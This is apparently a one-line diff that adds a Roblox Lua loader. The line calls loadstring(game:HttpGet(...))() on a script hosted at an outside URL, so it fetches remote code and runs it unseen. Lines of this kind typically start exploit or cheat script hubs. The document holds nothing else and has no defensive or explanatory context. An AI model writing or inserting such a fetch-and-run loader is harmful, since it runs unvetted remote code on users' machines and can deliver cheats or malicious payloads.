@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.luaw.dev/scripts/0f57794aebf2c8c3bfc2601b7119dfa3.lua"))()
